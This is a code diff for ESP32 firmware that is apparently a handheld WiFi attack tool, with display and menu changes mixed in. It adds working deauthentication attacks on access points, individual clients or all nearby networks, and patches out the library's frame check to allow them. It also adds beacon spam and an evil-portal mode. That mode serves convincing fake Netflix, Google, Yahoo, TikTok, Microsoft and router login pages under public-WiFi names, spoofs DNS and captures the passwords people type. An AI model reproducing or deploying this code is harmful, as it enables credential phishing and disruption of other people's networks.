@@ -5,6 +5,7 @@
  * FOR USE ON YOUR OWN NETWORKS ONLY.
  */
 
+#include <math.h>
 #include <string.h>
 #include <stdlib.h>
 #include <stdio.h>
@@ -12,14 +13,6 @@
 #include "freertos/task.h"
 #include "freertos/semphr.h"
 #include "esp_wifi.h"
-
-/* Force sanity check to always pass */
-int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
-    (void)a; (void)b; (void)c;
-    return 0;
-}
-
-/* 绕过 IDF 库对 Deauth 帧的拦截 */
 #include "esp_wifi_types.h"
 #include "esp_event.h"
 #include "esp_system.h"
@@ -31,19 +24,28 @@ int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
 #include "driver/i2c.h"
 #include "lwip/sockets.h"
 
+/* Bypass IDF raw frame check for deauth */
+int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
+    (void)a; (void)b; (void)c;
+    return 0;
+}
+
 #define SDA_PIN     8
 #define SCL_PIN     9
 #define BTN_DOWN    GPIO_NUM_0
 #define BTN_SEL     GPIO_NUM_1
 #define BTN_UP      GPIO_NUM_2
 #define DEBOUNCE_MS 60
-#define IDLE_MS     8000
+#define IDLE_MS     20000
 
-#define MAX_APS   20
-#define SSID_LEN  33
+#define MAX_APS     20
+#define MAX_CLIENTS 12
+#define SSID_LEN    33
 
 /* ═══ SSD1306 ═══ */
 static uint8_t obuf[1024];
+static uint8_t pages_dirty[8];
+
 static void i2c_send(uint8_t *d,size_t n){
     i2c_cmd_handle_t h=i2c_cmd_link_create();
     i2c_master_start(h);
@@ -68,17 +70,39 @@ static void oled_init(void){
                  0x81,0xCF,0xD9,0xF1,0xDB,0x40,0xA4,0xA6,0xAF};
     for(int i=0;i<(int)sizeof(s);i++) ocmd(s[i]);
     memset(obuf,0,1024);
+    for(int i=0;i<8;i++) pages_dirty[i]=1;
 }
 static void oled_flush(void){
-    ocmd(0x21);ocmd(0);ocmd(127);ocmd(0x22);ocmd(0);ocmd(7);
-    uint8_t p[17];p[0]=0x40;
-    for(int i=0;i<1024;i+=16){memcpy(p+1,obuf+i,16);i2c_send(p,17);}
+    uint8_t p[17]; p[0]=0x40;
+    for(int pg=0;pg<8;pg++){
+        if(!pages_dirty[pg]) continue;
+        ocmd(0x21); ocmd(0); ocmd(127);
+        ocmd(0x22); ocmd(pg); ocmd(pg);
+        int base=pg*128;
+        for(int i=0;i<128;i+=16){
+            memcpy(p+1,obuf+base+i,16);
+            i2c_send(p,17);
+        }
+        pages_dirty[pg]=0;
+    }
 }
-static void oled_clear(void){memset(obuf,0,1024);}
+static void oled_clear(void){
+    for(int i=0;i<1024;i++){
+        if(obuf[i]){
+            obuf[i]=0;
+            pages_dirty[i/128]=1;
+        }
+    }
+}
 static void opx(int x,int y,uint8_t v){
     if(x<0||x>127||y<0||y>63)return;
-    if(v) obuf[(y/8)*128+x]|=(1<<(y%8));
-    else  obuf[(y/8)*128+x]&=~(1<<(y%8));
+    int pg=y/8;
+    uint8_t m=1<<(y%8);
+    uint8_t *p=&obuf[pg*128+x];
+    uint8_t old=*p;
+    if(v) *p|=m;
+    else  *p&=~m;
+    if(*p!=old) pages_dirty[pg]=1;
 }
 static void ohline(int y){for(int i=0;i<128;i++)opx(i,y,1);}
 static void orect(int x,int y,int w,int h,uint8_t v){
@@ -130,69 +154,134 @@ static void ostr_si(int x,int y,const char *s,int sc,bool inv){
     while(*s){ochar_si(x,y,*s++,sc,inv);x+=(5*sc+sc);}
 }
 
-/* ═══ IDLE MATRIX ═══ */
-#define MAT_COLS 16
-#define MAT_ROWS 8
-static uint8_t mat_col_y[MAT_COLS];
-static uint8_t mat_col_spd[MAT_COLS];
+/* ═══ MATRIX ═══ */
+#define MAT_COLS 32
+#define MAT_H    64
+static uint8_t mat_y[MAT_COLS];
+static uint8_t mat_spd[MAT_COLS];
+static uint8_t mat_len[MAT_COLS];
+static uint8_t mat_chr[MAT_COLS];
 static void mat_init(void){
     for(int i=0;i<MAT_COLS;i++){
-        mat_col_y[i]=esp_random()%(MAT_ROWS*8);
-        mat_col_spd[i]=1+(esp_random()%2);
+        mat_y[i]=esp_random()%MAT_H;
+        mat_spd[i]=1+(esp_random()%3);
+        mat_len[i]=5+(esp_random()%10);
+        mat_chr[i]=0x30+(esp_random()%40);
     }
 }
 static void mat_step(void){
     for(int i=0;i<MAT_COLS;i++){
-        mat_col_y[i]+=mat_col_spd[i];
-        if(mat_col_y[i]>MAT_ROWS*8+4){
-            mat_col_y[i]=0;
-            mat_col_spd[i]=1+(esp_random()%2);
+        mat_y[i]+=mat_spd[i];
+        if(mat_y[i]>MAT_H+mat_len[i]){
+            mat_y[i]=0;
+            mat_spd[i]=1+(esp_random()%3);
+            mat_len[i]=5+(esp_random()%10);
+            mat_chr[i]=0x30+(esp_random()%40);
         }
     }
 }
 static void mat_draw(void){
     for(int c=0;c<MAT_COLS;c++){
-        int x = 66 + c*4;
-        int yhead = mat_col_y[c];
-        for(int r=0;r<MAT_ROWS*8;r++){
-            int y = 64 - (yhead - r);
-            if(y<10||y>62) continue;
-            int dist = yhead - r;
-            if(dist<0) continue;
-            uint8_t bright;
-            if(dist<6) bright=1;
-            else if(dist<14) bright=(r&1);
-            else continue;
-            opx(x + (r&1), y, bright);
-            opx(x + 1, y, bright);
+        int x=(c*4)+1;
+        for(int r=0;r<mat_len[c];r++){
+            int y=(int)mat_y[c]-r;
+            if(y<0||y>=MAT_H) continue;
+            uint8_t br;
+            if(r==0)     br=1;
+            else if(r<3) br=1;
+            else if(r<7) br=(r&1);
+            else         br=0;
+            if(br){
+                uint8_t g=mat_chr[c]^(r*13);
+                opx(x,   y, (g>>0)&1);
+                opx(x+1, y, (g>>1)&1);
+                opx(x+2, y, (g>>2)&1);
+                opx(x,   y, 1);
+                opx(x+1, y, 1);
+            }
         }
     }
 }
 
 /* ═══ WHEEL ═══ */
 static float sel_anim=0.0f;
+static float sel_vel=0.0f;
 static int   sel_idx=0;
+static float anim_from=0.0f;
+static float anim_to=0.0f;
+static uint32_t anim_start_ms=0;
+static bool  anim_active=false;
+#define ANIM_DURATION_MS 550
+
 static void draw_wheel(const char **items,int count,const char *title){
     ostr_si(2,0,title,1,false);
+    char buf[24]; snprintf(buf,sizeof(buf),"%d/%d",sel_idx+1,count);
+    ostr_si(100,0,buf,1,false);
     ohline(9);
-    for(int off=-2; off<=1; off++){
-        float rel = (float)(sel_idx+off) - sel_anim;
-        int idx = sel_idx+off;
-        if(idx<0||idx>=count) continue;
-        int y = 30 + (int)(rel*20.0f);
-        if(y<-12||y>60) continue;
-        bool is_sel = (off==0);
-        int sc = is_sel ? 2 : 1;
-        int x = is_sel ? 6 : 14;
+
+    float anim = sel_anim;
+    for(int i=0;i<count;i++){
+        float rel = (float)i - anim;
+        if(rel < -2.5f || rel > 2.5f) continue;
+
+        int y = 32 + (int)(rel * 18.0f);
+        if(y < 12 || y > 56) continue;
+
+        float dist = fabsf(rel);
+        bool is_sel = (dist < 0.55f);
+
         if(is_sel){
-            orect(0,y-3,128,15,1);
-            ostr_si(x,y,items[idx],sc,true);
+            /* Highlight is now 19 pixels tall (was 18) */
+            orect(0, y-4, 128, 19, 1); 
+            
+            char selbuf[14]; 
+            snprintf(selbuf, sizeof(selbuf), "%.9s", items[i]);
+            int w = strlen(selbuf) * 12; 
+            int x = (128 - w) / 2;
+            if(x < 0) x = 0;
+            
+            ostr_si(x, y, selbuf, 2, true);
         } else {
-            ostr_si(x,y,items[idx],sc,false);
+            int xoff = (int)(dist * dist * 3.0f); 
+            int xpad = 6 + xoff;
+            char tmp[24]; snprintf(tmp, sizeof(tmp), "%.18s", items[i]);
+            int w = strlen(tmp) * 6;
+            int x = (128 - w) / 2 + xoff; 
+            if(x < xpad) x = xpad;
+            if(x + w > 128 - xpad) x = 128 - xpad - w;
+            ostr_si(x, y, tmp, 1, false);
+
+            int tick = 3 - (int)dist;
+            if(tick > 0){
+                for(int t=0;t<tick;t++){
+                    opx(2+t*3, y+3, 1);
+                    opx(125-t*3, y+3, 1);
+                }
+            }
+        }
+    }
+}
+
+static void draw_list(const char **items,int count,const char *title){
+    ostr_si(2,0,title,1,false);
+    ohline(9);
+    int start=sel_idx-2;
+    if(start<0) start=0;
+    if(start>count-5) start=(count>5)?count-5:0;
+    for(int i=0;i<5 && start+i<count;i++){
+        int idx=start+i;
+        int y=12+i*10;
+        char lbuf[24];
+        snprintf(lbuf, sizeof(lbuf), "%.20s", items[idx]);
+        if(idx==sel_idx){
+            orect(0,y-1,128,9,1);
+            ostr_si(4,y,lbuf,1,true);
+        } else {
+            ostr_si(4,y,lbuf,1,false);
         }
     }
     char buf[24]; snprintf(buf,sizeof(buf),"%d/%d",sel_idx+1,count);
-    ostr_si(96,0,buf,1,false);
+    ostr_si(98,0,buf,1,false);
 }
 
 /* ═══ WIFI ═══ */
@@ -202,9 +291,16 @@ typedef struct {
     uint8_t ch;
     int8_t  rssi;
 } ap_t;
+typedef struct {
+    uint8_t mac[6];
+    int8_t  rssi;
+    char    name[12];
+} client_t;
 
 static ap_t  aps[MAX_APS];
 static int   ap_count=0;
+static client_t clients[MAX_CLIENTS];
+static int   client_count=0;
 static SemaphoreHandle_t wifi_mtx;
 
 static esp_netif_t *ap_netif = NULL;
@@ -222,7 +318,6 @@ static uint8_t deauth_pkt[26]={
 };
 static uint8_t beacon_pkt[200];
 static int     beacon_len=0;
-
 static void build_beacon(const char *ssid,const uint8_t *bssid,uint8_t ch){
     int i=0;
     beacon_pkt[i++]=0x80;beacon_pkt[i++]=0x00;
@@ -241,9 +336,13 @@ static void build_beacon(const char *ssid,const uint8_t *bssid,uint8_t ch){
     beacon_pkt[i++]=0x82;beacon_pkt[i++]=0x84;beacon_pkt[i++]=0x8B;beacon_pkt[i++]=0x96;
     beacon_pkt[i++]=0x24;beacon_pkt[i++]=0x30;beacon_pkt[i++]=0x48;beacon_pkt[i++]=0x6C;
     beacon_pkt[i++]=0x03;beacon_pkt[i++]=0x01;beacon_pkt[i++]=ch;
+    beacon_pkt[i++]=0x32;beacon_pkt[i++]=0x04;beacon_pkt[i++]=0x0C;
+    beacon_pkt[i++]=0x12;beacon_pkt[i++]=0x18;beacon_pkt[i++]=0x60;
+    beacon_pkt[i++]=0x07;beacon_pkt[i++]=0x06;
+    beacon_pkt[i++]=0x55;beacon_pkt[i++]=0x53;beacon_pkt[i++]=0x20;
+    beacon_pkt[i++]=0x01;beacon_pkt[i++]=0x0B;beacon_pkt[i++]=0x1E;
     beacon_len=i;
 }
-
 static const char *funny_base[]={
     "FBI Surveillance Van","Not A Virus","Definitely Not FBI",
     "Pretty Fly For A WiFi","Get Your Own WiFi","Abraham Linksys",
@@ -262,81 +361,188 @@ static const char *make_funny_ssid(uint32_t idx){
     return funny_buf;
 }
 
-typedef enum { ATK_NONE=0, ATK_DEAUTH_AP, ATK_BEACON_SPAM } atk_t;
+static const char *oui_name(const uint8_t *m){
+    static const struct {uint8_t oui[3]; const char *name;} tbl[]={
+        {{0x00,0x03,0x93},"iPhone"},   {{0x00,0x17,0xF2},"iPhone"},
+        {{0x3C,0x2E,0xFF},"iPhone"},   {{0x8C,0x8E,0xF2},"iPhone"},
+        {{0x00,0x12,0xFB},"Samsung"},  {{0x34,0x23,0xBA},"Samsung"},
+        {{0x8C,0x71,0xF8},"Samsung"},  {{0xCC,0x07,0xAB},"Samsung"},
+        {{0x00,0x1A,0x11},"Google"},   {{0xF4,0xF5,0xD8},"Google"},
+        {{0x00,0x25,0x00},"Apple"},    {{0x00,0x1B,0x63},"Apple"},
+        {{0x00,0x26,0xBB},"Intel"},    {{0x00,0x1B,0x21},"Intel"},
+        {{0xB8,0x27,0xEB},"RPi"},      {{0xDC,0xA6,0x32},"RPi"},
+        {{0x00,0x1E,0xA9},"Nintendo"}, {{0x00,0x09,0xBF},"Nintendo"},
+        {{0x00,0x1E,0xAE},"Amazon"},   {{0x74,0xC2,0x46},"Amazon"}
+    };
+    for(int i=0;i<(int)(sizeof(tbl)/sizeof(tbl[0]));i++)
+        if(memcmp(m,tbl[i].oui,3)==0) return tbl[i].name;
+    return NULL;
+}
+
+typedef enum { ATK_NONE=0, ATK_DEAUTH_AP, ATK_DEAUTH_CLIENT, ATK_DEAUTH_ALL, ATK_BEACON_SPAM } atk_t;
 static atk_t   atk_mode=ATK_NONE;
 static volatile bool atk_active=false;
 static volatile uint32_t atk_sent=0;
 static int     atk_ap=0;
+static int     atk_client=0;
+static int     atk_all_idx=0;
 static uint32_t beacon_idx=0;
+
+static void send_deauth_bcast(int ap){
+    esp_wifi_set_channel(aps[ap].ch,WIFI_SECOND_CHAN_NONE);
+    vTaskDelay(pdMS_TO_TICKS(3));
+    memcpy(deauth_pkt+4,(uint8_t[]){0xFF,0xFF,0xFF,0xFF,0xFF,0xFF},6);
+    memcpy(deauth_pkt+10,aps[ap].bssid,6);
+    memcpy(deauth_pkt+16,aps[ap].bssid,6);
+    for(int j=0;j<32;j++){
+        esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,deauth_pkt,sizeof(deauth_pkt),false);
+        if(e==ESP_OK) atk_sent++;
+        vTaskDelay(pdMS_TO_TICKS(1));
+    }
+}
+static void send_deauth_client(int ap,const uint8_t *mac){
+    esp_wifi_set_channel(aps[ap].ch,WIFI_SECOND_CHAN_NONE);
+    vTaskDelay(pdMS_TO_TICKS(3));
+    memcpy(deauth_pkt+4,mac,6);
+    memcpy(deauth_pkt+10,aps[ap].bssid,6);
+    memcpy(deauth_pkt+16,aps[ap].bssid,6);
+    for(int j=0;j<32;j++){
+        esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,deauth_pkt,sizeof(deauth_pkt),false);
+        if(e==ESP_OK) atk_sent++;
+        vTaskDelay(pdMS_TO_TICKS(1));
+    }
+}
 
 static void attack_task(void *arg){
     while(1){
         if(!atk_active){vTaskDelay(pdMS_TO_TICKS(100));continue;}
         xSemaphoreTake(wifi_mtx,portMAX_DELAY);
-        if(atk_mode==ATK_DEAUTH_AP){
+        if(atk_mode==ATK_DEAUTH_AP){ esp_wifi_set_promiscuous(true); send_deauth_bcast(atk_ap); }
+        else if(atk_mode==ATK_DEAUTH_CLIENT){ esp_wifi_set_promiscuous(true); send_deauth_client(atk_ap,clients[atk_client].mac); }
+        else if(atk_mode==ATK_DEAUTH_ALL){
             esp_wifi_set_promiscuous(true);
-            esp_wifi_set_channel(aps[atk_ap].ch,WIFI_SECOND_CHAN_NONE);
-            vTaskDelay(pdMS_TO_TICKS(5));
-            /* direction 1: kick clients (DA=bcast) */
-            memcpy(deauth_pkt+4,(uint8_t[]){0xFF,0xFF,0xFF,0xFF,0xFF,0xFF},6);
-            memcpy(deauth_pkt+10,aps[atk_ap].bssid,6);
-            memcpy(deauth_pkt+16,aps[atk_ap].bssid,6);
-            for(int j=0;j<32;j++){
-                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,deauth_pkt,sizeof(deauth_pkt),false);
-                if(e==ESP_OK) atk_sent++;
-                else if(atk_sent==0) printf("deauth tx err=%d\n",(int)e);
-                vTaskDelay(pdMS_TO_TICKS(1));
-            }
-            /* direction 2: AP sees client left (DA=AP, SA=bcast) */
-            memcpy(deauth_pkt+4,aps[atk_ap].bssid,6);
-            memcpy(deauth_pkt+10,(uint8_t[]){0xFF,0xFF,0xFF,0xFF,0xFF,0xFF},6);
-            memcpy(deauth_pkt+16,aps[atk_ap].bssid,6);
-            for(int j=0;j<32;j++){
-                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,deauth_pkt,sizeof(deauth_pkt),false);
-                if(e==ESP_OK) atk_sent++;
-                else if(atk_sent==0) printf("deauth tx err=%d\n",(int)e);
-                vTaskDelay(pdMS_TO_TICKS(1));
-            }
+            if(ap_count>0){ send_deauth_bcast(atk_all_idx); atk_all_idx=(atk_all_idx+1)%ap_count; }
         } else if(atk_mode==ATK_BEACON_SPAM){
             esp_wifi_set_promiscuous(true);
-            for(int b=0;b<6;b++){
-                uint8_t fb[6];
-                fb[0]=0x02;
+            static const uint8_t chans[]={1,6,11,3,9,2,7,4,10,5,8};
+            static int ch_idx=0;
+            esp_wifi_set_max_tx_power(84); 
+            esp_wifi_set_channel(chans[ch_idx],WIFI_SECOND_CHAN_NONE);
+            vTaskDelay(pdMS_TO_TICKS(2));
+            for(int b=0;b<50;b++){
+                uint8_t fb[6]; fb[0]=0x02;
                 for(int j=1;j<6;j++) fb[j]=esp_random()&0xFF;
                 const char *name=make_funny_ssid(beacon_idx++);
-                uint8_t ch=(uint8_t)((esp_random()%11)+1);
-                esp_wifi_set_channel(ch,WIFI_SECOND_CHAN_NONE);
-                build_beacon(name,fb,ch);
+                build_beacon(name,fb,chans[ch_idx]);
                 esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,beacon_pkt,beacon_len,false);
                 if(e==ESP_OK) atk_sent++;
-                vTaskDelay(pdMS_TO_TICKS(4));
+                vTaskDelay(pdMS_TO_TICKS(2));
             }
+            ch_idx=(ch_idx+1)%11;
+            vTaskDelay(pdMS_TO_TICKS(30));
         }
         xSemaphoreGive(wifi_mtx);
         vTaskDelay(pdMS_TO_TICKS(40));
     }
 }
 
-/* ═══ EVIL PORTAL ═══ */
-static const char *portal_html =
-"<html><head><title>WiFi Login</title><style>body{font-family:sans-serif;"
-"text-align:center;margin-top:60px}input{border:1px solid #ccc;padding:10px;"
-"width:240px;display:block;margin:8px auto;border-radius:4px}"
-".btn{background:#2a7;color:#fff;border:0;padding:10px 40px;border-radius:4px}"
-"</style></head><body><h2>Network Login Required</h2>"
-"<form method=POST action=/creds>"
-"<input name=user placeholder='Username or Email'>"
-"<input name=pass type=password placeholder='Password'>"
-"<br><button class=btn type=submit>Connect</button></form></body></html>";
+/* EVIL PORTAL PAGES */
+static const char *page_netflix =
+"<!DOCTYPE html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>Netflix</title><style>"
+"body{margin:0;font-family:'Helvetica Neue',Arial,sans-serif;background:#000;color:#fff}"
+".banner{background:#000;padding:20px 0;text-align:center}.logo{font-size:42px;font-weight:900;color:#e50914;letter-spacing:-3px}"
+".box{background:rgba(0,0,0,0.75);max-width:400px;margin:40px auto;padding:40px;border-radius:4px}"
+"h1{font-size:28px;margin:0 0 24px;font-weight:700}input{width:100%;box-sizing:border-box;padding:16px;margin-bottom:16px;background:#333;border:0;border-radius:4px;color:#fff;font-size:16px}"
+".btn{width:100%;padding:16px;background:#e50914;border:0;border-radius:4px;color:#fff;font-size:16px;font-weight:700;cursor:pointer}"
+"</style></head><body><div class=banner><div class=logo>NETFLIX</div></div>"
+"<div class=box><h1>Sign In</h1><form method=POST action=/creds><input name=email placeholder='Email or phone number' required><input name=pass type=password placeholder='Password' required>"
+"<button class=btn type=submit>Sign In</button></form></div></body></html>";
+static const char *page_google =
+"<!DOCTYPE html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>Sign in - Google Accounts</title><style>"
+"body{margin:0;font-family:'Google Sans',Roboto,Arial,sans-serif;background:#fff;color:#202124;display:flex;align-items:center;justify-content:center;min-height:100vh}"
+".card{width:100%;max-width:448px;padding:48px 40px 36px;border:1px solid #dadce0;border-radius:8px;text-align:center}"
+".g{font-size:32px;font-weight:500;margin-bottom:16px}.g span:nth-child(1){color:#4285f4}.g span:nth-child(2){color:#ea4335}.g span:nth-child(3){color:#fbbc05}.g span:nth-child(4){color:#4285f4}.g span:nth-child(5){color:#34a853}.g span:nth-child(6){color:#ea4335}"
+"h1{font-size:24px;font-weight:400;margin:0 0 32px}input{width:100%;box-sizing:border-box;padding:13px 15px;border:1px solid #dadce0;border-radius:4px;font-size:16px;margin-bottom:24px;outline:none}"
+".btn{background:#1a73e8;color:#fff;border:0;padding:10px 24px;border-radius:4px;font-size:14px;font-weight:500;}"
+"</style></head><body><div class=card><div class=g><span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span></div>"
+"<h1>Sign in</h1><form method=POST action=/creds><input name=email type=email placeholder='Email or phone' required><input name=pass type=password placeholder='Enter your password' required>"
+"<button class=btn type=submit>Next</button></form></div></body></html>";
+static const char *page_yahoo =
+"<!DOCTYPE html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>Yahoo</title><style>"
+"body{margin:0;font-family:'Helvetica Neue',Arial,sans-serif;background:#f0f3f5;min-height:100vh}"
+".head{background:#fff;padding:12px 24px;border-bottom:1px solid #e0e4e9}.ylogo{color:#6001d2;font-size:28px;font-weight:900;letter-spacing:-2px}"
+".card{background:#fff;max-width:360px;margin:40px auto;padding:32px;border:1px solid #e0e4e9;border-radius:8px;text-align:center}"
+"h1{font-size:22px;margin:0 0 8px;color:#232a31}input{width:100%;box-sizing:border-box;padding:14px;border:1px solid #b0b8c1;border-radius:4px;font-size:15px;margin-bottom:12px}"
+".btn{width:100%;padding:14px;background:#6001d2;color:#fff;border:0;border-radius:24px;font-size:15px;font-weight:700;}"
+"</style></head><body><div class=head><div class=ylogo>yahoo!</div></div><div class=card><h1>Sign in</h1><form method=POST action=/creds>"
+"<input name=email placeholder='Yahoo ID or email' required><input name=pass type=password placeholder='Password' required><button class=btn type=submit>Sign in</button></form></div></body></html>";
+static const char *page_tiktok =
+"<!DOCTYPE html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>TikTok</title><style>"
+"body{margin:0;font-family:ProximaNova,Arial,sans-serif;background:#fff;color:#161823;display:flex;align-items:center;justify-content:center;min-height:100vh}"
+".card{width:100%;max-width:380px;padding:32px;text-align:center}.logo{font-size:40px;font-weight:900;letter-spacing:-2px;margin-bottom:32px}"
+".logo span:nth-child(1){color:#fe2c55}.logo span:nth-child(2){color:#25f4ee}.logo span:nth-child(3){color:#000}"
+"h1{font-size:20px;font-weight:700;margin:0 0 24px}input{width:100%;box-sizing:border-box;padding:12px;border:1px solid #c9ccd1;border-radius:4px;font-size:15px;margin-bottom:12px;outline:none}"
+".btn{width:100%;padding:14px;background:#fe2c55;color:#fff;border:0;border-radius:4px;font-size:15px;font-weight:600;margin-top:8px}"
+"</style></head><body><div class=card><div class=logo><span>T</span><span>i</span><span>k</span><span>Tok</span></div>"
+"<h1>Log in to TikTok</h1><form method=POST action=/creds><input name=user placeholder='Phone number, email, or username' required><input name=pass type=password placeholder='Password' required>"
+"<button class=btn type=submit>Log in</button></form></div></body></html>";
+static const char *page_microsoft =
+"<!DOCTYPE html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>Sign in to your account</title><style>"
+"body{margin:0;font-family:'Segoe UI',Tahoma,Arial,sans-serif;background:#f2f2f2;display:flex;align-items:center;justify-content:center;min-height:100vh}"
+".card{background:#fff;width:100%;max-width:440px;padding:44px;box-shadow:0 2px 6px rgba(0,0,0,0.2)}"
+".logo{display:flex;gap:2px;margin-bottom:16px}.sq{width:13px;height:13px}"
+".sq:nth-child(1){background:#f25022}.sq:nth-child(2){background:#7fba00}.sq:nth-child(3){background:#00a4ef}.sq:nth-child(4){background:#ffb900}"
+"h1{font-size:24px;font-weight:600;margin:0 0 16px}input{width:100%;box-sizing:border-box;padding:8px 12px;border:1px solid #666;border-bottom:2px solid #0067b8;font-size:15px;margin-bottom:16px;outline:none}"
+".btn{background:#0067b8;color:#fff;border:0;padding:8px 32px;font-size:15px;font-weight:600;}"
+"</style></head><body><div class=card><div class=logo><div class=sq></div><div class=sq></div><div class=sq></div><div class=sq></div></div>"
+"<h1>Sign in</h1><form method=POST action=/creds><input name=email type=email placeholder='Email, phone, or Skype' required><input name=pass type=password placeholder='Password' required>"
+"<div style='text-align:right'><button class=btn type=submit>Next</button></div></form></div></body></html>";
+static const char *page_router =
+"<!DOCTYPE html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>Router Login</title><style>"
+"body{margin:0;font-family:Arial,sans-serif;background:linear-gradient(135deg,#1e3c72,#2a5298);min-height:100vh;display:flex;align-items:center;justify-content:center}"
+".card{background:#fff;width:100%;max-width:340px;padding:32px;border-radius:8px;box-shadow:0 10px 30px rgba(0,0,0,0.3);text-align:center}"
+".brand{font-size:20px;font-weight:700;color:#1e3c72;margin-bottom:20px}h1{font-size:18px;margin:0 0 24px;color:#333}"
+"input{width:100%;box-sizing:border-box;padding:12px;border:1px solid #ccc;border-radius:4px;font-size:14px;margin-bottom:12px}"
+".btn{width:100%;padding:12px;background:#1e3c72;color:#fff;border:0;border-radius:4px;font-size:14px;font-weight:600;}"
+"</style></head><body><div class=card><div class=brand>Router Admin</div><h1>Login Required</h1><form method=POST action=/creds>"
+"<input name=user placeholder='Username' value='admin' required><input name=pass type=password placeholder='Password' required><button class=btn type=submit>Login</button></form></div></body></html>";
+
+static const char *ssid_presets[]={
+    "School WiFi","Airport WiFi","Free WiFi","Hotel WiFi",
+    "Coffee Shop WiFi","Guest Network","Library WiFi","Mall WiFi",
+    "Restaurant WiFi","Public WiFi","Campus WiFi","Office Guest",
+};
+#define N_SSID_PRESETS 12
+static const char *page_names[]={"Netflix","Google","Yahoo","TikTok","Microsoft","Router"};
+static const char *page_htmls[]={NULL,NULL,NULL,NULL,NULL,NULL};
+#define N_PAGES 6
+static int portal_page_idx=0;
+static int chosen_ssid_idx=0;
+static int chosen_page_idx=0;
 
 #define MAX_CREDS 8
 static char creds_buf[MAX_CREDS][128];
 static volatile int  creds_count=0;
 static httpd_handle_t http_server=NULL;
+static void *portal_html_ptr=NULL;
+static int   portal_html_len=0;
 
 static esp_err_t portal_get_handler(httpd_req_t *req){
     httpd_resp_set_type(req,"text/html");
-    httpd_resp_send(req,portal_html,strlen(portal_html));
+    httpd_resp_set_hdr(req,"Cache-Control","no-store");
+    httpd_resp_send(req,(const char*)portal_html_ptr,portal_html_len);
+    return ESP_OK;
+}
+static esp_err_t probe_redirect_handler(httpd_req_t *req){
+    httpd_resp_set_status(req,"302 Found");
+    httpd_resp_set_hdr(req,"Location","http://192.168.4.1/");
+    httpd_resp_set_hdr(req,"Cache-Control","no-store");
+    httpd_resp_send(req,"",0);
+    return ESP_OK;
+}
+static esp_err_t gen204_handler(httpd_req_t *req){
+    httpd_resp_set_status(req,"204 No Content");
+    httpd_resp_send(req,"",0);
     return ESP_OK;
 }
 static esp_err_t creds_post_handler(httpd_req_t *req){
@@ -367,14 +573,19 @@ static void dns_task(void *arg){
         if(n<12) continue;
         uint8_t resp[512];
         memcpy(resp,pkt,n);
-        resp[2]|=0x80; resp[7]=1;
+        resp[2]|=0x80; /* QR = response */
+        resp[3]|=0x80; /* RA = recursion available */
+        resp[6]=0; resp[7]=1; /* Answer count = 1 */
+        
         int rlen=n;
-        resp[rlen++]=0xC0;resp[rlen++]=0x0C;
-        resp[rlen++]=0x00;resp[rlen++]=0x01;
-        resp[rlen++]=0x00;resp[rlen++]=0x01;
-        resp[rlen++]=0x00;resp[rlen++]=0x00;resp[rlen++]=0x00;resp[rlen++]=0x3C;
-        resp[rlen++]=0x00;resp[rlen++]=0x04;
-        resp[rlen++]=192;resp[rlen++]=168;resp[rlen++]=4;resp[rlen++]=1;
+        /* Add Answer Record: point to the question name, Type A, Class IN, TTL 60, IP 192.168.4.1 */
+        resp[rlen++]=0xC0;resp[rlen++]=0x0C; /* Name pointer */
+        resp[rlen++]=0x00;resp[rlen++]=0x01; /* Type A */
+        resp[rlen++]=0x00;resp[rlen++]=0x01; /* Class IN */
+        resp[rlen++]=0x00;resp[rlen++]=0x00;resp[rlen++]=0x00;resp[rlen++]=0x3C; /* TTL 60s */
+        resp[rlen++]=0x00;resp[rlen++]=0x04; /* Data length */
+        resp[rlen++]=192;resp[rlen++]=168;resp[rlen++]=4;resp[rlen++]=1; /* 192.168.4.1 */
+        
         sendto(sock,resp,rlen,0,(struct sockaddr*)&client,clen);
     }
     close(sock);
@@ -393,17 +604,23 @@ static void start_evil_portal(const char *ssid){
     apcfg.ap.channel=1;
     esp_wifi_set_config(WIFI_IF_AP,&apcfg);
     esp_netif_dhcps_start(ap_netif);
+    portal_html_ptr=(void*)page_htmls[portal_page_idx];
+    portal_html_len=strlen((const char*)portal_html_ptr);
     httpd_config_t hcfg=HTTPD_DEFAULT_CONFIG();
     hcfg.lru_purge_enable=true;
     if(httpd_start(&http_server,&hcfg)==ESP_OK){
         httpd_uri_t root={.uri="/",.method=HTTP_GET,.handler=portal_get_handler};
         httpd_uri_t cred={.uri="/creds",.method=HTTP_POST,.handler=creds_post_handler};
-        httpd_uri_t gen204={.uri="/generate_204",.method=HTTP_GET,.handler=portal_get_handler};
-        httpd_uri_t hotspot={.uri="/hotspot-detect.html",.method=HTTP_GET,.handler=portal_get_handler};
+        httpd_uri_t gen204={.uri="/generate_204",.method=HTTP_GET,.handler=gen204_handler};
+        httpd_uri_t hotspot={.uri="/hotspot-detect.html",.method=HTTP_GET,.handler=probe_redirect_handler};
+        httpd_uri_t ncsi={.uri="/ncsi.txt",.method=HTTP_GET,.handler=probe_redirect_handler};
+        httpd_uri_t redir={.uri="/redirect",.method=HTTP_GET,.handler=probe_redirect_handler};
         httpd_register_uri_handler(http_server,&root);
         httpd_register_uri_handler(http_server,&cred);
         httpd_register_uri_handler(http_server,&gen204);
         httpd_register_uri_handler(http_server,&hotspot);
+        httpd_register_uri_handler(http_server,&ncsi);
+        httpd_register_uri_handler(http_server,&redir);
     }
     dns_run=true;
     xTaskCreate(dns_task,"dns",4096,NULL,3,&dns_h);
@@ -419,13 +636,23 @@ static void stop_evil_portal(void){
     esp_wifi_set_promiscuous_rx_cb(promisc_rx);
 }
 
-/* ═══ SCAN + BG ═══ */
 static const char *ap_names[MAX_APS];
 static char ap_name_buf[MAX_APS][20];
+static const char *client_names[MAX_CLIENTS];
+static char client_name_buf[MAX_CLIENTS][20];
+
